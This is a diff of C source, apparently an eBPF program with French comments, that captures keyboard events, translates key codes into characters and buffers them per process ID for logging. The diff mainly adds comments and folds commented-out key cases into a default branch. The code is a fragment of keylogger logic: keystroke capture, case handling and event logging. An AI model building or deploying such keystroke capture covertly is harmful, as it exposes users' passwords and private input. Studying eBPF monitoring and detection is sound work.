@@ -91,6 +91,7 @@ char read_from_buffer(struct msg_buffer *msg_buf, int index) {
     return msg_buf->msg[index];  // Retourne le caractère à l'index spécifié
 }
 
+// Fonction pour réinitialier le tampon
 void clear_buffer(struct msg_buffer *msg_buf) {
     init_buffer(msg_buf);  // Réinitialise le tampon
 }
@@ -102,6 +103,7 @@ void clear_buffer(struct msg_buffer *msg_buf) {
 
 //}
 
+// Fonction pour afficher le contenu du tampon
 static __inline void display_buffer(struct pt_regs *ctx, struct msg_buffer *msg_buf, u32 pid) {
      struct log_event event = {};
      event.pid = pid;
@@ -146,34 +148,6 @@ static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buff
     char c = 0;
     bpf_printk("Processing key: %d\n", key);
     switch (key) {
-        // Gestion des caractères alphabétiques (majuscule ou minuscule)
-        /*case KEY_A ... KEY_Z:
-            // Si Capslock ou Shift est activé, on ajoute une majuscule
-            if (is_uppercase) {
-                add_to_buffer(msg_buf, key);  // Ajouter directement la lettre majuscule
-            } else {
-                add_to_buffer(msg_buf, key + 'a' - 'A');  // Convertir en minuscule
-            }
-            break;
-        */
-        // Gestion des chiffres et symboles spéciaux
-        /*case KEY_A ... KEY_Z:
-        case KEY_1 ... KEY_0:
-        case KEY_COMMA:
-        case KEY_DOT:
-        case KEY_MINUS:
-        case KEY_EQUAL:
-        case KEY_SPACE:
-            //add_to_buffer(msg_buf, key);
-            c = translate_linux_key_code(key, is_uppercase);
-            //bpf_printk("Key translation: key=%d - char=%c\n", key, c);
-            if (c != 0) {
-                add_to_buffer(msg_buf, c);
-            }
-            break;
-        */
-
-  
         // Gestion de la touche BACKSPACE (supprimer la dernière entrée)
         case KEY_BACKSPACE:
             remove_from_buffer(msg_buf);
@@ -190,12 +164,12 @@ static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buff
             //display_buffer(msg_buf);
             break;
 
-
         // Gestion de la touche CAPSLOCK (toggle majuscule/minuscule)
         case KEY_CAPSLOCK:
             *capslock = !*capslock;  // Inverser l'état de Capslock
             break;
-
+        
+        // Gestion des caractères alphanumériques (majuscule ou minuscule)
         default:
             c = translate_linux_key_code(key, is_uppercase);
             if (c != 0) {
